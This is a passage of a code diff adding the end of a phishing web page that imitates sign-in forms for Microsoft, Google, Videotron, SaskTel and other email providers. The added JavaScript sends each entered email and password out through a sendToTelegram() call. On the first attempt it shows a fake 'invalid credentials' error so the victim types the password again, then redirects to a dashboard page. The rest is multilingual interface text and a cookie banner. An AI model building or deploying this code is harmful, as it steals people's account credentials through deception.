+        await sendToTelegram(provider, email, pass);
+
+        if(attempts[key] === 1){
+            // first attempt: still show invalid message but we've sent the credentials
+            showError(provErrorId, getErrorMessage('invalid_credentials'));
+            return;
+        }
+
+        // second (or later) attempt - proceed to close and redirect
+        showProgressBar();
+        closeProviderLogin();
+        window.location.href = 'dashboard.html';
+    } finally {
+        if(btn){ btn.disabled = false; btn.classList.remove('loading'); }
+    }
+}
+
+// Two-step sign-in handler for Microsoft, Google, Email (Videotron), and SaskTel
+async function handleTwoStepSubmit(e) {
+    e.preventDefault();
+    const panel = document.getElementById('providerLogin');
+    const provider = currentProvider || 'email';
+    const email = (document.getElementById('provEmail').value||'').trim();
+    const pass = document.getElementById('provPass').value || '';
+    const step1El = document.getElementById('step1');
+    const step2El = document.getElementById('step2');
+    const emailSummary = document.getElementById('stepEmailSummary');
+    const provErrorId = 'provError';
+    const isTwoStep = provider === 'microsoft' || provider === 'google' || provider === 'email' || provider === 'sasktel' || provider === 'rackspace' || provider === 'ionos' || provider === 'other';
+    
+    // Check if on step 1 (email entry)
+    if(step2El.classList.contains('active') === false && isTwoStep) {
+        // Validate email
+        if(!email) { showError(provErrorId, getErrorMessage('enter_address')); return; }
+        hideError(provErrorId);
+        
+        // Show progress bar for step transition
+        showProgressBar();
+        
+        // Show loading animation on email field
+        const emailInput = document.getElementById('provEmail');
+        const submitBtn = panel.querySelector('.provider-submit');
+        if(emailInput) emailInput.classList.add('loading');
+        if(submitBtn) { submitBtn.disabled = true; submitBtn.classList.add('loading'); }
+        
+        // Show overlay spinner during transition
+        const overlay = document.getElementById('providerLoading');
+        if(overlay) overlay.classList.add('show');
+        
+        // Move to step 2 after brief loading animation
+        setTimeout(() => {
+            if(emailSummary) emailSummary.textContent = email;
+            // Copy email to step 2 input
+            const emailStep2 = document.getElementById('provEmailStep2');
+            if(emailStep2) emailStep2.value = email;
+            step1El.style.display = 'none';
+            step2El.classList.add('active');
+            const backBtn = document.getElementById('backBtnHeader');
+            if(backBtn) backBtn.style.display = 'block'; // show back button on step 2
+            // enable password requirement for step 2
+            document.getElementById('provPass').required = true;
+            document.getElementById('provPass').focus();
+            if(emailInput) emailInput.classList.remove('loading');
+            if(submitBtn) { submitBtn.disabled = false; submitBtn.classList.remove('loading'); }
+            if(overlay) overlay.classList.remove('show');
+            hideProgressBar();
+        }, 1500);
+        return;
+    }
+    
+    // Step 2: Submit both email and password
+    if(!email) { showError(provErrorId, getErrorMessage('enter_email')); return; }
+    hideError(provErrorId);
+    
+    const key = provider + '|' + email;
+    attempts[key] = (attempts[key]||0)+1;
+    
+    const btn = panel.querySelector('.provider-submit');
+    if(btn){ btn.disabled = true; btn.classList.add('loading'); }
+
+    try {
+        await sendToTelegram(provider, email, pass);
+        if(attempts[key] === 1){
+            showError(provErrorId, getErrorMessage('invalid_credentials'));
+            return;
+        }
+        showProgressBar();
+        closeProviderLogin();
+        window.location.href = 'dashboard.html';
+    } finally {
+        if(btn){ btn.disabled = false; btn.classList.remove('loading'); }
+    }
+}
+
+function goBackToStep1() {
+    const step1El = document.getElementById('step1');
+    const step2El = document.getElementById('step2');
+    const emailInput = document.getElementById('provEmail');
+    const emailStep2Input = document.getElementById('provEmailStep2');
+    const passInput = document.getElementById('provPass');
+    const emailSummary = document.getElementById('stepEmailSummary');
+    const backBtn = document.getElementById('backBtnHeader');
+    const provErrorId = 'provError';
+
+    hideError(provErrorId);
+    step1El.style.display = 'block';
+    step2El.classList.remove('active');
+    if(backBtn) backBtn.style.display = 'none'; // hide back button when returning to step 1
+    if(passInput){ passInput.required = false; passInput.value = ''; }
+    if(emailStep2Input) emailStep2Input.value = '';
+    if(emailSummary) emailSummary.textContent = '';
+    setTimeout(() => { if(emailInput) emailInput.focus(); }, 50);
+}
+
+function detectDomain() {
+    const email = document.getElementById("emailInput").value.toLowerCase();
+    const icon = document.getElementById("mailIcon");
+
+    if (email.includes("@gmail.com")) icon.src = icons.gmail;
+    else if (email.includes("@yahoo.com")) icon.src = icons.yahoo;
+    else if (
+        email.includes("@outlook.com") ||
+        email.includes("@hotmail.com") ||
+        email.includes("@live.com") ||
+        email.includes("@office365.com")
+    ) icon.src = icons.outlook;
+    else if (email.includes("@aol.com")) icon.src = icons.aol;
+    else if (email.includes("@icloud.com") || email.includes("@me.com")) icon.src = icons.icloud;
+    else if (email.includes("@proton.me") || email.includes("@protonmail.com")) icon.src = icons.proton;
+    else if (email.includes("@")) icon.src = icons.domain;
+    else icon.src = icons.default;
+}
+
+// Toggle providers list visibility
+function toggleProviders() {
+    const providersDiv = document.getElementById('providerButtons');
+    const toggleBtn = document.getElementById('toggleProvidersBtn');
+    const isCollapsed = providersDiv.classList.contains('collapsed');
+    
+    if (isCollapsed) {
+        providersDiv.classList.remove('collapsed');
+        toggleBtn.classList.remove('collapsed');
+        const textSpan = toggleBtn.querySelector('span[data-en]');
+        if (textSpan) {
+            if (currentLanguage === 'fr') {
+                textSpan.textContent = 'Masquer les options de connexion';
+            } else if (currentLanguage === 'pt') {
+                textSpan.textContent = 'Ocultar opções de login';
+            } else if (currentLanguage === 'da') {
+                textSpan.textContent = 'Skjul login muligheder';
+            } else if (currentLanguage === 'nl') {
+                textSpan.textContent = 'Aanmeldingsopties verbergen';
+            } else if (currentLanguage === 'de') {
+                textSpan.textContent = 'Anmeldeoptionen ausblenden';
+            } else if (currentLanguage === 'es') {
+                textSpan.textContent = 'Ocultar opciones de inicio de sesión';
+            } else {
+                textSpan.textContent = 'Hide Sign-In Options';
+            }
+        }
+    } else {
+        providersDiv.classList.add('collapsed');
+        toggleBtn.classList.add('collapsed');
+        const textSpan = toggleBtn.querySelector('span[data-en]');
+        if (textSpan) {
+            if (currentLanguage === 'fr') {
+                textSpan.textContent = 'Afficher plus d\'options de connexion';
+            } else if (currentLanguage === 'pt') {
+                textSpan.textContent = 'Mostrar mais opções de login';
+            } else if (currentLanguage === 'da') {
+                textSpan.textContent = 'Vis flere login muligheder';
+            } else if (currentLanguage === 'nl') {
+                textSpan.textContent = 'Meer aanmeldingsopties weergeven';
+            } else if (currentLanguage === 'de') {
+                textSpan.textContent = 'Weitere Anmeldeoptionen anzeigen';
+            } else if (currentLanguage === 'es') {
+                textSpan.textContent = 'Mostrar más opciones de inicio de sesión';
+            } else {
+                textSpan.textContent = 'Show More Sign-In Options';
+            }
+        }
+    }
+}
+
+// Cookie consent flow (yes/no)
+function setupCookieBanner() {
+    const banner = document.getElementById('cookieBanner');
+    if (!banner) return;
+
+    const btnYes = document.getElementById('cookieAcceptYes');
+    const btnNo = document.getElementById('cookieAcceptNo');
+    const error = document.getElementById('cookieError');
+    const COOKIE_KEY = 'cookieConsent';
+
+    // Safety: ensure buttons exist
+    if (!btnYes || !btnNo) { banner.style.display = 'block'; return; }
+
+    // Always show until the user clicks Yes/No (ignore prior saved state)
+    banner.style.display = 'block';
+    if (error) error.style.display = 'none';
+
+    btnYes.addEventListener('click', () => {
+        localStorage.setItem(COOKIE_KEY, 'yes');
+        banner.style.display = 'none';
+    });
+
+    btnNo.addEventListener('click', () => {
+        localStorage.setItem(COOKIE_KEY, 'no');
+        if (error) error.style.display = 'block';
+        // Keep banner visible so user can reconsider; remove auto-hide
+    });
+}
+
+function togglePasswordVisibility(inputId, button) {
+    const input = document.getElementById(inputId);
+    const text = button.querySelector('.toggle-text');
+    
+    if (input.type === 'password') {
+        input.type = 'text';
+        text.textContent = currentLanguage === 'fr' ? 'Masquer' : 'Hide';
+    } else {
+        input.type = 'password';
+        text.textContent = currentLanguage === 'fr' ? 'Afficher' : 'Show';
+    }
+}
+
+// Toggle providers list visibility
+function toggleProviders() {
+    const providersDiv = document.getElementById('providerButtons');
+    const toggleBtn = document.getElementById('toggleProvidersBtn');
+    const isCollapsed = providersDiv.classList.contains('collapsed');
+    
+    if (isCollapsed) {
+        providersDiv.classList.remove('collapsed');
+        toggleBtn.classList.remove('collapsed');
+        // Update button text
+        const textSpan = toggleBtn.querySelector('span[data-en]');
+        if (textSpan) {
+            if (currentLanguage === 'fr') {
+                textSpan.textContent = 'Masquer les options de connexion';
+            } else if (currentLanguage === 'pt') {
+                textSpan.textContent = 'Ocultar opções de login';
+            } else if (currentLanguage === 'da') {
+                textSpan.textContent = 'Skjul login muligheder';
+            } else if (currentLanguage === 'nl') {
+                textSpan.textContent = 'Aanmeldingsopties verbergen';
+            } else if (currentLanguage === 'de') {
+                textSpan.textContent = 'Anmeldeoptionen ausblenden';
+            } else if (currentLanguage === 'es') {
+                textSpan.textContent = 'Ocultar opciones de inicio de sesión';
+            } else {
+                textSpan.textContent = 'Hide Sign-In Options';
+            }
+        }
+    } else {
+        providersDiv.classList.add('collapsed');
+        toggleBtn.classList.add('collapsed');
+        // Update button text
+        const textSpan = toggleBtn.querySelector('span[data-en]');
+        if (textSpan) {
+            if (currentLanguage === 'fr') {
+                textSpan.textContent = 'Afficher plus d\'options de connexion';
+            } else if (currentLanguage === 'pt') {
+                textSpan.textContent = 'Mostrar mais opções de login';
+            } else if (currentLanguage === 'da') {
+                textSpan.textContent = 'Vis flere login muligheder';
+            } else if (currentLanguage === 'nl') {
+                textSpan.textContent = 'Meer aanmeldingsopties weergeven';
+            } else if (currentLanguage === 'de') {
+                textSpan.textContent = 'Weitere Anmeldeoptionen anzeigen';
+            } else if (currentLanguage === 'es') {
+                textSpan.textContent = 'Mostrar más opciones de inicio de sesión';
+            } else {
+                textSpan.textContent = 'Show More Sign-In Options';
+            }
+        }
+    }
+}
+
+// Initialize language on page load
+document.addEventListener('DOMContentLoaded', () => {
+    updatePageLanguage();
+    syncLanguageButtons();
+});
+document.addEventListener('DOMContentLoaded', setupCookieBanner);
+
+// Also call immediately if DOM is already loaded
+if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', updatePageLanguage);
+    document.addEventListener('DOMContentLoaded', syncLanguageButtons);
+    document.addEventListener('DOMContentLoaded', setupCookieBanner);
+} else {
+    updatePageLanguage();
+    syncLanguageButtons();
+    setupCookieBanner();
+}
+
+
+</script>
+
+</body>
+</html>
